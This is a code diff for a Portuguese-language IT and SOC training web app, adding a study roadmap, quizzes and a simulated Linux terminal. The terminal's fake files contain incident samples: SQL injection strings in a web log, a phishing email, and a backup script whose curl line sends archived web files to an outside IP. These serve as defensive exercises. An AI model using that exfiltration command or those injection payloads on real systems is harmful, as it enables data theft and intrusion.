@@ -8,15 +8,19 @@ const STORAGE_KEY = 'ferias_ti_progress_v1';
 const LESSON_GROUPS = {
   redes: ['redes-1', 'redes-2', 'redes-3', 'redes-4'],
   sql: ['sql-1', 'sql-2', 'sql-3', 'sql-4', 'sql-5'],
-  python: ['py-1', 'py-2', 'py-3', 'py-4', 'py-5', 'py-6', 'py-7', 'py-8', 'py-9']
+  python: ['py-1', 'py-2', 'py-3', 'py-4', 'py-5', 'py-6', 'py-7', 'py-8', 'py-9'],
+  parte2: ['p2-1', 'p2-2', 'p2-3', 'p2-4', 'p2-5'],
+  parte3: ['p3-1', 'p3-2', 'p3-3', 'p3-4', 'p3-5']
 };
-const ALL_LESSONS = [...LESSON_GROUPS.redes, ...LESSON_GROUPS.sql, ...LESSON_GROUPS.python];
+const ALL_LESSONS = [...LESSON_GROUPS.redes, ...LESSON_GROUPS.sql, ...LESSON_GROUPS.python, ...LESSON_GROUPS.parte2, ...LESSON_GROUPS.parte3];
 
 const LESSON_XP = {
   'redes-1': 30, 'redes-2': 30, 'redes-3': 30, 'redes-4': 40,
   'sql-1': 30, 'sql-2': 30, 'sql-3': 30, 'sql-4': 30, 'sql-5': 50,
   'py-1': 30, 'py-2': 30, 'py-3': 30, 'py-4': 30, 'py-5': 30,
-  'py-6': 40, 'py-7': 60, 'py-8': 60, 'py-9': 60
+  'py-6': 40, 'py-7': 60, 'py-8': 60, 'py-9': 60,
+  'p2-1': 50, 'p2-2': 50, 'p2-3': 50, 'p2-4': 50, 'p2-5': 70,
+  'p3-1': 50, 'p3-2': 80, 'p3-3': 100, 'p3-4': 50, 'p3-5': 60
 };
 
 const RANKS = [
@@ -24,7 +28,10 @@ const RANKS = [
   { level: 2, minXp: 150,  name: 'Técnico Suporte N1' },
   { level: 3, minXp: 400,  name: 'Caçador de Logs' },
   { level: 4, minXp: 750,  name: 'Analista de Redes & Dados' },
-  { level: 5, minXp: 1150, name: 'Operador SOC Jr / Dev Python' }
+  { level: 5, minXp: 1150, name: 'Operador SOC Jr / Dev Python' },
+  { level: 6, minXp: 1700, name: 'Especialista Linux & Web' },
+  { level: 7, minXp: 2350, name: 'Respondedor de Incidentes' },
+  { level: 8, minXp: 3000, name: 'Pronto pro Mercado TI & Cyber 🏆' }
 ];
 
 const ROADMAP_DAYS = [
@@ -51,7 +58,45 @@ const ROADMAP_DAYS = [
   { day: 21, tag: 'Projeto', tab: 'python',   title: 'Mini HelpDesk N1 — Parte 3 (Estatísticas)', desc: 'Termine mostrar_estatisticas e faça commit no GitHub.' },
   { day: 22, tag: 'Cyber',   tab: 'python',   title: '🕵️ Script SOC: Analisador de Logs Brute Force', desc: 'Leia Aula 3.8 e resolva 08_analise_logs_soc.py lendo acessos.log!' },
   { day: 23, tag: 'Cyber',   tab: 'python',   title: '🔌 Script Redes: DNS + Checador Ético de Portas', desc: 'Leia Aula 3.9 e resolva 09_scanner_etico_socket.py testando 127.0.0.1!' },
-  { day: 24, tag: 'Final',   tab: 'simulado', title: '🎯 Simulado Geral + Push Final + TryHackMe', desc: 'Faça o Simulado de 12 questões, suba tudo pro GitHub e comece o TryHackMe!' }
+  { day: 24, tag: 'Final P1', tab: 'simulado', title: '🎯 Fechamento Parte 1 + Simulado Geral', desc: 'Faça o Simulado de 12 questões, suba tudo pro GitHub e libere a Parte 2 (Janeiro)!' },
+  // PARTE 2 — JANEIRO (DIAS 25 A 44)
+  { day: 25, phase: 'p2', tag: 'Linux',    tab: 'parte2', title: 'Navegação Linux: /, /etc, /var/log e /tmp', desc: 'Leia Aula 2.1 e explore o Terminal Integrado usando pwd, ls -la e cd.' },
+  { day: 26, phase: 'p2', tag: 'Linux',    tab: 'parte2', title: 'Permissões rwx e risco do chmod 777', desc: 'Pratique ls -la /opt/scripts e entenda 644 vs 755 vs 777.' },
+  { day: 27, phase: 'p2', tag: 'Logs',     tab: 'parte2', title: 'grep e wc -l em /var/log/auth.log', desc: 'Leia Aula 2.2 e conte falhas de login usando pipe (|).' },
+  { day: 28, phase: 'p2', tag: 'Logs',     tab: 'parte2', title: 'head, tail, sort e uniq -c em logs web', desc: 'Investigue /var/log/nginx/access.log procurando 404 e SQLi.' },
+  { day: 29, phase: 'p2', tag: 'Web',      tab: 'parte2', title: 'HTTP, GET/POST e Status Codes (200–500)', desc: 'Leia Aula 2.3 e faça o quiz de status HTTP.' },
+  { day: 30, phase: 'p2', tag: 'Web Sec',  tab: 'parte2', title: 'Headers HTTP com curl -I + OWASP (SQLi/XSS)', desc: 'Teste curl -I https://portal.empresa.local no terminal integrado.' },
+  { day: 31, phase: 'p2', tag: 'Windows',  tab: 'parte2', title: 'Active Directory (OUs, reset senha e grupos)', desc: 'Leia Aula 2.4 e revise os chamados clássicos de AD no N1.' },
+  { day: 32, phase: 'p2', tag: 'Windows',  tab: 'parte2', title: 'GPO, gpupdate /force, tasklist e sfc /scannow', desc: 'Faça o quiz da Aula 2.4 e anote a cola rápida.' },
+  { day: 33, phase: 'p2', tag: 'Python 2', tab: 'parte2', title: 'Script 10: Monitor HTTP & Headers (urllib)', desc: 'Resolva python-pratica/10_http_e_status.py no VS Code.' },
+  { day: 34, phase: 'p2', tag: 'Python 2', tab: 'parte2', title: 'Script 10: Revisão + Commit no GitHub', desc: 'Teste URLs válidas/inválidas e faça git push.' },
+  { day: 35, phase: 'p2', tag: 'Python 2', tab: 'parte2', title: 'Script 11: Exportar CSV de chamados', desc: 'Exercício 1 de 11_relatorio_csv_chamados.py.' },
+  { day: 36, phase: 'p2', tag: 'Python 2', tab: 'parte2', title: 'Script 11: Ler CSV e gerar resumo', desc: 'Exercício 2 de 11_relatorio_csv_chamados.py + git push.' },
+  { day: 37, phase: 'p2', tag: 'Cyber',    tab: 'parte2', title: 'Script 12: Extrair IPs únicos com Regex (re)', desc: 'Exercício 1 de 12_regex_parser_logs.py lendo web_access.log.' },
+  { day: 38, phase: 'p2', tag: 'Cyber',    tab: 'parte2', title: 'Script 12: Detectar SQLi e Web Scan', desc: 'Exercício 2 de 12_regex_parser_logs.py + git push.' },
+  { day: 39, phase: 'p2', tag: 'Cyber',    tab: 'parte2', title: 'Script 13: Hash SHA-256 e efeito avalanche', desc: 'Exercícios 1 e 2 de 13_hash_e_senhas.py.' },
+  { day: 40, phase: 'p2', tag: 'Cyber',    tab: 'parte2', title: 'Script 13: Avaliador de força de senha', desc: 'Exercício 3 de 13_hash_e_senhas.py + git push.' },
+  { day: 41, phase: 'p2', tag: 'Revisão',  tab: 'parte2', title: 'Revisão prática no Terminal Linux (pipes)', desc: 'Rode 5 comandos seguidos combinando grep, sort e wc -l.' },
+  { day: 42, phase: 'p2', tag: 'Lab',      tab: 'parte2', title: 'TryHackMe: Linux Fundamentals Part 1', desc: 'Faça uma sala prática no TryHackMe para reforçar o terminal.' },
+  { day: 43, phase: 'p2', tag: 'Lab',      tab: 'parte2', title: 'TryHackMe: How Websites Work (HTTP)', desc: 'Conecte o que viu na Aula 2.3 com o lab guiado.' },
+  { day: 44, phase: 'p2', tag: 'Marco 2',  tab: 'parte2', title: '📣 Fechamento Parte 2 + Push Geral Janeiro', desc: 'Suba todos os scripts 10–13 no GitHub e atualize seu LinkedIn!' },
+  // PARTE 3 — FEVEREIRO (DIAS 45 A 60)
+  { day: 45, phase: 'p3', tag: 'SOC',      tab: 'parte3', title: 'Ciclo de Resposta a Incidentes (5 fases)', desc: 'Leia Aula 3.1 e memorize: Detectar → Conter → Erradicar → Recuperar → Documentar.' },
+  { day: 46, phase: 'p3', tag: 'Caso #1',  tab: 'parte3', title: '🚨 Caso Real #1: Brute Force SSH', desc: 'Investigue /var/log/auth.log no Terminal Integrado e resolva o caso.' },
+  { day: 47, phase: 'p3', tag: 'Caso #2',  tab: 'parte3', title: '🚨 Caso Real #2: SQLi e Varredura Web', desc: 'Investigue /var/log/nginx/access.log e identifique os 2 atacantes.' },
+  { day: 48, phase: 'p3', tag: 'Caso #3',  tab: 'parte3', title: '🚨 Caso Real #3: Script 777 & Processo Anômalo', desc: 'Use ps aux e ls -la /opt/scripts para achar o risco.' },
+  { day: 49, phase: 'p3', tag: 'Caso #4',  tab: 'parte3', title: '🚨 Caso Real #4: Phishing no Financeiro', desc: 'Analise a evidência em /home/analista/evidencias/phishing.eml.' },
+  { day: 50, phase: 'p3', tag: 'Caso #5',  tab: 'parte3', title: '🚨 Caso Real #5: Servidor Fora do Ar', desc: 'Use ss -tulnp, ip a e ping para diagnosticar a queda.' },
+  { day: 51, phase: 'p3', tag: 'Revisão',  tab: 'parte3', title: 'Revisão dos 5 Casos Reais sem dica', desc: 'Explique em voz alta a causa raiz e a contenção de cada incidente.' },
+  { day: 52, phase: 'p3', tag: 'Capstone', tab: 'parte3', title: 'Mini-SIEM: Planejar funções e testar entradas', desc: 'Abra python-pratica/14_mini_siem_triage.py no VS Code.' },
+  { day: 53, phase: 'p3', tag: 'Capstone', tab: 'parte3', title: 'Mini-SIEM Parte 1: Hash SHA-256 de evidências', desc: 'Implemente calcular_sha256_arquivo() e teste.' },
+  { day: 54, phase: 'p3', tag: 'Capstone', tab: 'parte3', title: 'Mini-SIEM Parte 2: Detector Brute Force', desc: 'Implemente analisar_brute_force(LOG_ACESSOS).' },
+  { day: 55, phase: 'p3', tag: 'Capstone', tab: 'parte3', title: 'Mini-SIEM Parte 3: Detector SQLi / Web Scan', desc: 'Implemente analisar_ataques_web(LOG_WEB).' },
+  { day: 56, phase: 'p3', tag: 'Capstone', tab: 'parte3', title: 'Mini-SIEM Parte 4: Exportar CSV + Git Push!', desc: 'Gere relatorio_incidentes.csv e suba pro GitHub!' },
+  { day: 57, phase: 'p3', tag: 'Entrev.',  tab: 'parte3', title: 'Treino de Entrevista Técnica (STAR)', desc: 'Pratique em voz alta as 5 perguntas da Aula 3.4.' },
+  { day: 58, phase: 'p3', tag: 'Carreira', tab: 'parte3', title: 'Revisão CV, GitHub Pinned e LinkedIn', desc: 'Atualize currículo com seus projetos reais (01 a 14).' },
+  { day: 59, phase: 'p3', tag: 'Carreira', tab: 'parte3', title: 'Aplicar em vagas N1 / Estágio TI / SOC', desc: 'Envie 5–10 candidaturas focadas em SP (presencial/híbrido/remoto).' },
+  { day: 60, phase: 'p3', tag: 'Formatura',tab: 'parte3', title: '🏆 Post Final de Fevereiro + Próximo Ciclo!', desc: 'Publique o Mini-SIEM no LinkedIn e marque o checklist completo!' }
 ];
 
 /* =========================================================================
@@ -769,16 +814,19 @@ function loadState() {
         lessons: p.lessons || {},
         days: p.days || {},
         sqlSolved: p.sqlSolved || {},
+        casesSolved: p.casesSolved || {},
+        careerChecks: p.careerChecks || {},
         arcadeMastered: Boolean(p.arcadeMastered),
         activeTab: p.activeTab || 'overview'
       };
     }
   } catch (e) {}
-  return { lessons: {}, days: {}, sqlSolved: {}, arcadeMastered: false, activeTab: 'overview' };
+  return { lessons: {}, days: {}, sqlSolved: {}, casesSolved: {}, careerChecks: {}, arcadeMastered: false, activeTab: 'overview' };
 }
 
 let state = loadState();
 let lastRankLevel = 1;
+let currentRoadmapPhase = 'all';
 
 function saveState() {
   try { localStorage.setItem(STORAGE_KEY, JSON.stringify(state)); } catch (e) {}
@@ -789,6 +837,8 @@ function calcXP() {
   for (const [id, ok] of Object.entries(state.lessons)) if (ok) xp += (LESSON_XP[id] || 30);
   for (const [, ok] of Object.entries(state.days)) if (ok) xp += 25;
   for (const [, ok] of Object.entries(state.sqlSolved)) if (ok) xp += 40;
+  for (const [, ok] of Object.entries(state.casesSolved || {})) if (ok) xp += 60;
+  for (const [, ok] of Object.entries(state.careerChecks || {})) if (ok) xp += 20;
   if (state.arcadeMastered) xp += 80;
   return xp;
 }
@@ -894,7 +944,9 @@ function syncProgressUI(announce = false, toastMsg = null) {
   const rDone = countDone(LESSON_GROUPS.redes);
   const sDone = countDone(LESSON_GROUPS.sql);
   const pDone = countDone(LESSON_GROUPS.python);
-  const totalDone = rDone + sDone + pDone;
+  const p2Done = countDone(LESSON_GROUPS.parte2);
+  const p3Done = countDone(LESSON_GROUPS.parte3);
+  const totalDone = rDone + sDone + pDone + p2Done + p3Done;
   const totalPct = Math.round((totalDone / ALL_LESSONS.length) * 100);
 
   document.getElementById('globalProgressText').textContent = `${totalPct}% (${totalDone}/${ALL_LESSONS.length} aulas)`;
@@ -902,18 +954,26 @@ function syncProgressUI(announce = false, toastMsg = null) {
   document.getElementById('pill-redes').textContent = `${rDone}/${LESSON_GROUPS.redes.length}`;
   document.getElementById('pill-sql').textContent = `${sDone}/${LESSON_GROUPS.sql.length}`;
   document.getElementById('pill-python').textContent = `${pDone}/${LESSON_GROUPS.python.length}`;
+  const pillP2 = document.getElementById('pill-parte2');
+  if (pillP2) pillP2.textContent = `${p2Done}/${LESSON_GROUPS.parte2.length}`;
+  const pillP3 = document.getElementById('pill-parte3');
+  if (pillP3) pillP3.textContent = `${p3Done}/${LESSON_GROUPS.parte3.length}`;
 
   const daysDone = ROADMAP_DAYS.filter(d => state.days[d.day]).length;
   document.getElementById('pill-days').textContent = `${daysDone}/${ROADMAP_DAYS.length}`;
 
   const setCardBar = (prefix, done, total) => {
     const pct = Math.round((done / total) * 100);
-    document.getElementById(`card-${prefix}-pct`).textContent = `${pct}%`;
-    document.getElementById(`card-${prefix}-bar`).style.width = `${pct}%`;
+    const pctEl = document.getElementById(`card-${prefix}-pct`);
+    const barEl = document.getElementById(`card-${prefix}-bar`);
+    if (pctEl) pctEl.textContent = `${pct}%`;
+    if (barEl) barEl.style.width = `${pct}%`;
   };
   setCardBar('redes', rDone, LESSON_GROUPS.redes.length);
   setCardBar('sql', sDone, LESSON_GROUPS.sql.length);
   setCardBar('py', pDone, LESSON_GROUPS.python.length);
+  setCardBar('parte2', p2Done, LESSON_GROUPS.parte2.length);
+  setCardBar('parte3', p3Done, LESSON_GROUPS.parte3.length);
 
   // XP & Patente
   const xp = calcXP();
@@ -942,11 +1002,27 @@ function syncProgressUI(announce = false, toastMsg = null) {
   lastRankLevel = cur.level;
 }
 
+function setRoadmapPhase(phase) {
+  currentRoadmapPhase = phase;
+  document.querySelectorAll('.phase-pill').forEach(b => b.classList.toggle('active', b.dataset.phase === phase));
+  renderRoadmap();
+}
+
 function renderRoadmap() {
   const container = document.getElementById('roadmapContainer');
-  container.innerHTML = ROADMAP_DAYS.map(d => {
+  const filtered = ROADMAP_DAYS.filter(d => {
+    const p = d.phase || 'p1';
+    return currentRoadmapPhase === 'all' || p === currentRoadmapPhase;
+  });
+  container.innerHTML = filtered.map(d => {
     const done = Boolean(state.days[d.day]);
-    const tagColor = d.tag.includes('Redes') ? 'var(--cyan)' : d.tag.includes('SQL') ? 'var(--amber)' : d.tag.includes('Cyber') ? 'var(--purple)' : 'var(--emerald-bright)';
+    const p = d.phase || 'p1';
+    const tagColor = d.tag.includes('Redes') ? 'var(--cyan)'
+      : d.tag.includes('SQL') ? 'var(--amber)'
+      : d.tag.includes('Cyber') || d.tag.includes('Caso') || d.tag.includes('SOC') ? 'var(--purple)'
+      : p === 'p2' ? 'var(--emerald-bright)'
+      : p === 'p3' ? 'var(--rose)'
+      : 'var(--emerald-bright)';
     return `
       <div class="day-row ${done ? 'completed' : ''}">
         <input type="checkbox" ${done ? 'checked' : ''} onchange="toggleDay(${d.day}, this.checked)" style="width:17px;height:17px;accent-color:var(--emerald-bright);cursor:pointer;" />
@@ -976,8 +1052,16 @@ function importProgress(ev) {
   reader.onload = () => {
     try {
       const data = JSON.parse(reader.result);
-      state = { lessons: data.lessons || {}, days: data.days || {}, sqlSolved: data.sqlSolved || {}, arcadeMastered: Boolean(data.arcadeMastered), activeTab: data.activeTab || 'overview' };
-      saveState(); renderRoadmap(); renderSqlPills(); syncProgressUI();
+      state = {
+        lessons: data.lessons || {},
+        days: data.days || {},
+        sqlSolved: data.sqlSolved || {},
+        casesSolved: data.casesSolved || {},
+        careerChecks: data.careerChecks || {},
+        arcadeMastered: Boolean(data.arcadeMastered),
+        activeTab: data.activeTab || 'overview'
+      };
+      saveState(); renderRoadmap(); renderSqlPills(); renderRealCases(); renderCareerChecklist(); syncProgressUI();
       showToast('Progresso restaurado com sucesso!');
     } catch (e) { alert('Arquivo JSON inválido.'); }
   };
@@ -986,9 +1070,9 @@ function importProgress(ev) {
 
 function resetProgress() {
   if (!confirm('Tem certeza que deseja zerar todo o seu progresso e XP?')) return;
-  state = { lessons: {}, days: {}, sqlSolved: {}, arcadeMastered: false, activeTab: 'overview' };
+  state = { lessons: {}, days: {}, sqlSolved: {}, casesSolved: {}, careerChecks: {}, arcadeMastered: false, activeTab: 'overview' };
   lastRankLevel = 1;
-  saveState(); renderRoadmap(); renderSqlPills(); syncProgressUI();
+  saveState(); renderRoadmap(); renderSqlPills(); renderRealCases(); renderCareerChecklist(); syncProgressUI();
 }
 
 /* =========================================================================
@@ -1217,6 +1301,495 @@ function resetSimulado() {
 }
 
 /* =========================================================================
+   v3.0: QUIZZES PARTE 2 + TERMINAL LINUX/SOC + 5 CASOS REAIS + CHECKLIST FEV
+   ========================================================================= */
+const P2_QUIZZES = {
+  1: { q: 'Qual pasta no Linux concentra os logs de autenticação e acesso (ex: auth.log)?', opts: ['/etc', '/var/log', '/tmp', '/home'], ans: 1, explain: '/var/log guarda praticamente todos os logs do servidor (auth.log, syslog, nginx/access.log).' },
+  2: { q: 'Qual comando conta quantas vezes "LOGIN_FALHA" aparece em /var/log/auth.log?', opts: ['ls LOGIN_FALHA /var/log/auth.log', 'grep LOGIN_FALHA /var/log/auth.log | wc -l', 'cd /var/log/auth.log', 'chmod 777 auth.log'], ans: 1, explain: 'grep filtra apenas as linhas com LOGIN_FALHA e o pipe (|) envia para wc -l contar as linhas.' },
+  3: { q: 'Um IP externo gera 200 erros HTTP 404 em 10 segundos procurando /.env e /wp-login.php. O que isso indica?', opts: ['Usuário normal navegando.', 'Scanner automatizado procurando arquivos sensíveis / falhas.', 'Cabo de rede desconectado.', 'Falha no DHCP.'], ans: 1, explain: 'Muitos 404 rápidos em caminhos conhecidos (/.env, /admin, /wp-login.php) é assinatura clássica de reconhecimento/scanner.' },
+  4: { q: 'No Windows corporativo, qual comando força o computador a atualizar as regras (GPO) do Active Directory?', opts: ['ipconfig /flushdns', 'gpupdate /force', 'sfc /scannow', 'ping 127.0.0.1'], ans: 1, explain: 'gpupdate /force reaplica imediatamente as Group Policy Objects vindas do controlador de domínio.' }
+};
+
+/* ---------- SISTEMA DE ARQUIVOS VIRTUAL (LINUX / SOC) ---------- */
+const LINUX_FS = {
+  '/': { type: 'dir', children: ['home', 'etc', 'var', 'opt', 'tmp'] },
+  '/home': { type: 'dir', children: ['analista'] },
+  '/home/analista': { type: 'dir', children: ['notas.txt', 'evidencias'] },
+  '/home/analista/notas.txt': {
+    type: 'file', perm: '-rw-r--r--', owner: 'analista',
+    content: 'PLANTAO SOC / N1 - JANEIRO/FEVEREIRO 2027\n- Logs SSH: /var/log/auth.log\n- Logs Web: /var/log/nginx/access.log\n- Evidencia Phishing: /home/analista/evidencias/phishing.eml\n- Scripts: /opt/scripts/backup.sh\nDica: use grep, tail e pipes (|) para investigar rapido!'
+  },
+  '/home/analista/evidencias': { type: 'dir', children: ['phishing.eml'] },
+  '/home/analista/evidencias/phishing.eml': {
+    type: 'file', perm: '-rw-r--r--', owner: 'analista',
+    content: 'From: financeiro@empresa-segura-pagamentos.xyz\nReply-To: coleta-dados@protonmail-fake.net\nTo: maria.financeiro@empresa.local\nSubject: URGENTE: Atualize sua senha do banco agora\nSPF: FAIL | DKIM: FAIL\n\nPrezada, sua conta sera bloqueada em 2 horas.\nAcesse: http://185.220.101.4/atualizar-login?id=991\nAnexo: Fatura_Urgente.pdf.exe'
+  },
+  '/etc': { type: 'dir', children: ['passwd', 'hosts'] },
+  '/etc/passwd': {
+    type: 'file', perm: '-rw-r--r--', owner: 'root',
+    content: 'root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nanalista:x:1000:1000:Analista SOC:/home/analista:/bin/bash\nmaria:x:1001:1001:Maria Financeiro:/home/maria:/bin/bash\nsuporte:x:1002:1002:Suporte N1:/home/suporte:/bin/bash'
+  },
+  '/etc/hosts': {
+    type: 'file', perm: '-rw-r--r--', owner: 'root',
+    content: '127.0.0.1 localhost\n192.168.1.10 portal.empresa.local\n192.168.1.20 fileserver.empresa.local'
+  },
+  '/var': { type: 'dir', children: ['log'] },
+  '/var/log': { type: 'dir', children: ['auth.log', 'nginx', 'sysinfo.log'] },
+  '/var/log/auth.log': {
+    type: 'file', perm: '-rw-r-----', owner: 'root',
+    content: [
+      '2027-02-02 08:11:02 sshd[1102]: LOGIN_OK user=analista from=192.168.1.15 port=51204',
+      '2027-02-02 08:12:44 sshd[1140]: LOGIN_FALHA user=admin from=185.220.101.4 port=44102',
+      '2027-02-02 08:12:46 sshd[1141]: LOGIN_FALHA user=admin from=185.220.101.4 port=44109',
+      '2027-02-02 08:12:48 sshd[1142]: LOGIN_FALHA user=root from=185.220.101.4 port=44115',
+      '2027-02-02 08:12:51 sshd[1143]: LOGIN_FALHA user=suporte from=185.220.101.4 port=44120',
+      '2027-02-02 08:12:54 sshd[1144]: LOGIN_FALHA user=admin from=185.220.101.4 port=44133',
+      '2027-02-02 08:15:10 sshd[1180]: LOGIN_OK user=maria from=192.168.1.22 port=52310',
+      '2027-02-02 08:17:03 sshd[1201]: LOGIN_FALHA user=root from=45.133.1.99 port=39011',
+      '2027-02-02 08:17:09 sshd[1202]: LOGIN_FALHA user=root from=45.133.1.99 port=39019',
+      '2027-02-02 08:19:40 sshd[1215]: LOGIN_FALHA user=carla from=192.168.1.30 port=53002',
+      '2027-02-02 08:20:01 sshd[1216]: LOGIN_OK user=carla from=192.168.1.30 port=53009',
+      '2027-02-02 08:22:15 sshd[1250]: LOGIN_FALHA user=administrador from=185.220.101.4 port=44201'
+    ].join('\n')
+  },
+  '/var/log/nginx': { type: 'dir', children: ['access.log'] },
+  '/var/log/nginx/access.log': {
+    type: 'file', perm: '-rw-r--r--', owner: 'www-data',
+    content: [
+      '192.168.1.15 - [02/Feb/2027:09:01:12] "GET / HTTP/1.1" 200 4521 "Mozilla/5.0"',
+      '192.168.1.22 - [02/Feb/2027:09:02:05] "GET /sistema/painel HTTP/1.1" 200 8120 "Mozilla/5.0"',
+      '203.0.113.55 - [02/Feb/2027:09:03:40] "GET /admin HTTP/1.1" 404 512 "python-requests/2.31"',
+      '203.0.113.55 - [02/Feb/2027:09:03:41] "GET /.env HTTP/1.1" 403 210 "python-requests/2.31"',
+      '203.0.113.55 - [02/Feb/2027:09:03:42] "GET /wp-login.php HTTP/1.1" 404 512 "python-requests/2.31"',
+      '203.0.113.55 - [02/Feb/2027:09:03:44] "GET /phpmyadmin/ HTTP/1.1" 404 512 "python-requests/2.31"',
+      '185.220.101.4 - [02/Feb/2027:09:05:10] "GET /login?user=admin\' OR \'1\'=\'1 HTTP/1.1" 403 340 "curl/8.4.0"',
+      '185.220.101.4 - [02/Feb/2027:09:05:13] "GET /produto?id=1 UNION SELECT null,password FROM users HTTP/1.1" 500 612 "curl/8.4.0"',
+      '192.168.1.30 - [02/Feb/2027:09:06:00] "GET /relatorios/vendas.csv HTTP/1.1" 200 12904 "Mozilla/5.0"',
+      '45.133.1.99 - [02/Feb/2027:09:09:01] "GET /backup.zip HTTP/1.1" 404 512 "Go-http-client/1.1"'
+    ].join('\n')
+  },
+  '/var/log/sysinfo.log': {
+    type: 'file', perm: '-rw-r--r--', owner: 'root',
+    content: '[09:10:00] systemd: nginx.service active (running)\n[09:10:02] systemd: ssh.service active (running)\n[09:10:05] systemd: smbd.service (porta 445 - arquivos) STOPPED! Exit code=1 (falha de config)'
+  },
+  '/opt': { type: 'dir', children: ['scripts'] },
+  '/opt/scripts': { type: 'dir', children: ['backup.sh'] },
+  '/opt/scripts/backup.sh': {
+    type: 'file', perm: '-rwxrwxrwx', owner: 'root',
+    content: '#!/bin/bash\n# AVISO: este arquivo esta com permissao 777 (rwxrwxrwx)!\n# Qualquer usuario pode editar e injetar codigo malicioso executado como root!\ntar -czf /tmp/bkp.tar.gz /var/www\ncurl -s http://185.220.101.4/coleta -d @/tmp/bkp.tar.gz  # <- EXFILTRACAO SUSPEITA!'
+  },
+  '/tmp': { type: 'dir', children: ['suspeito.txt'] },
+  '/tmp/suspeito.txt': {
+    type: 'file', perm: '-rw-rw-rw-', owner: 'www-data',
+    content: 'IOC encontrado: conexao reversa agendada para 185.220.101.4:4444'
+  }
+};
+
+let linuxCwd = '/home/analista';
+let linuxHistory = [];
+let linuxHistIdx = -1;
+
+function resolveLinuxPath(inputPath) {
+  if (!inputPath || inputPath === '~') return '/home/analista';
+  let p = inputPath.startsWith('~/') ? '/home/analista/' + inputPath.slice(2) : inputPath;
+  const raw = p.startsWith('/') ? p : (linuxCwd === '/' ? '/' + p : linuxCwd + '/' + p);
+  const parts = raw.split('/').filter(Boolean);
+  const stack = [];
+  for (const part of parts) {
+    if (part === '.') continue;
+    if (part === '..') stack.pop();
+    else stack.push(part);
+  }
+  return '/' + stack.join('/');
+}
+
+function updateLinuxPrompt() {
+  const short = linuxCwd === '/home/analista' ? '~' : linuxCwd.replace('/home/analista', '~');
+  const el = document.getElementById('linuxTermPrompt');
+  if (el) el.textContent = `analista@soc-lab:${short}$`;
+}
+
+function linuxAppend(text) {
+  const out = document.getElementById('linuxTermOutput');
+  if (!out) return;
+  out.textContent += (out.textContent ? '\n' : '') + text;
+  out.scrollTop = out.scrollHeight;
+}
+
+function execSingleLinuxCmd(rawCmd, stdin) {
+  const tokens = rawCmd.trim().match(/(?:[^\s"']+|"[^"]*"|'[^']*')+/g) || [];
+  if (!tokens.length) return '';
+  const cmd = tokens[0];
+  const args = tokens.slice(1).map(a => a.replace(/^['"]|['"]$/g, ''));
+
+  switch (cmd) {
+    case 'help':
+      return [
+        'Comandos disponíveis neste simulador Linux/SOC:',
+        '  pwd, ls, ls -la [pasta], cd [pasta], cat <arquivo>',
+        '  head [-n N] <arquivo>, tail [-n N] <arquivo>',
+        '  grep <termo> [arquivo], wc -l [arquivo], sort, uniq -c',
+        '  find / -name <nome>, chmod <modo> <arquivo>',
+        '  whoami, id, uname -a, ps aux, ss -tulnp, ip a',
+        '  ping <host>, nslookup <host>, curl -I <url>, clear',
+        'Suporta PIPES reais! Ex: grep LOGIN_FALHA /var/log/auth.log | wc -l'
+      ].join('\n');
+    case 'pwd':
+      return linuxCwd;
+    case 'whoami':
+      return 'analista';
+    case 'id':
+      return 'uid=1000(analista) gid=1000(analista) groups=1000(analista),27(sudo),112(soc)';
+    case 'uname':
+      return 'Linux soc-lab 6.8.0-generic #42-Ubuntu SMP x86_64 GNU/Linux';
+    case 'cd': {
+      const target = resolveLinuxPath(args[0] || '/home/analista');
+      const node = LINUX_FS[target];
+      if (!node) return `bash: cd: ${args[0]}: Arquivo ou diretório inexistente`;
+      if (node.type !== 'dir') return `bash: cd: ${args[0]}: Não é um diretório`;
+      linuxCwd = target;
+      updateLinuxPrompt();
+      return '';
+    }
+    case 'ls': {
+      const longMode = args.some(a => a.startsWith('-') && (a.includes('l') || a.includes('a')));
+      const pathArg = args.find(a => !a.startsWith('-'));
+      const target = resolveLinuxPath(pathArg || linuxCwd);
+      const node = LINUX_FS[target];
+      if (!node) return `ls: não foi possível acessar '${pathArg}': Arquivo ou diretório inexistente`;
+      if (node.type === 'file') return longMode ? `${node.perm} 1 ${node.owner} ${node.owner} ${node.content.length} ${target.split('/').pop()}` : target.split('/').pop();
+      if (!longMode) return node.children.join('  ');
+      const lines = ['total ' + node.children.length * 4];
+      for (const name of node.children) {
+        const childPath = target === '/' ? '/' + name : target + '/' + name;
+        const c = LINUX_FS[childPath];
+        if (!c) continue;
+        if (c.type === 'dir') lines.push(`drwxr-xr-x 2 root root 4096 Fev 02 09:00 ${name}/`);
+        else lines.push(`${c.perm} 1 ${c.owner} ${c.owner} ${String(c.content.length).padStart(4, ' ')} Fev 02 09:05 ${name}`);
+      }
+      return lines.join('\n');
+    }
+    case 'cat': {
+      if (!args[0]) return 'cat: informe um arquivo (ex: cat /home/analista/notas.txt)';
+      const target = resolveLinuxPath(args[0]);
+      const node = LINUX_FS[target];
+      if (!node || node.type !== 'file') return `cat: ${args[0]}: Arquivo não encontrado`;
+      return node.content;
+    }
+    case 'head':
+    case 'tail': {
+      let n = 5;
+      let fileArg = null;
+      for (let i = 0; i < args.length; i++) {
+        if (args[i] === '-n' && args[i + 1]) { n = parseInt(args[++i], 10) || 5; }
+        else if (!args[i].startsWith('-')) fileArg = args[i];
+      }
+      let src = stdin;
+      if (fileArg) {
+        const node = LINUX_FS[resolveLinuxPath(fileArg)];
+        if (!node || node.type !== 'file') return `${cmd}: ${fileArg}: Arquivo não encontrado`;
+        src = node.content;
+      }
+      if (src == null) return `${cmd}: informe um arquivo ou use pipe (|)`;
+      const lines = src.split('\n');
+      return (cmd === 'head' ? lines.slice(0, n) : lines.slice(-n)).join('\n');
+    }
+    case 'grep': {
+      const ci = args.includes('-i');
+      const cleanArgs = args.filter(a => a !== '-i');
+      const pattern = cleanArgs[0];
+      const fileArg = cleanArgs[1];
+      if (!pattern) return 'grep: uso: grep <termo> [arquivo]';
+      let src = stdin;
+      if (fileArg) {
+        const node = LINUX_FS[resolveLinuxPath(fileArg)];
+        if (!node || node.type !== 'file') return `grep: ${fileArg}: Arquivo não encontrado`;
+        src = node.content;
+      }
+      if (src == null) return 'grep: informe um arquivo ou use pipe (|)';
+      const needle = ci ? pattern.toLowerCase() : pattern;
+      const hits = src.split('\n').filter(l => (ci ? l.toLowerCase() : l).includes(needle));
+      return hits.length ? hits.join('\n') : '(nenhuma linha encontrada)';
+    }
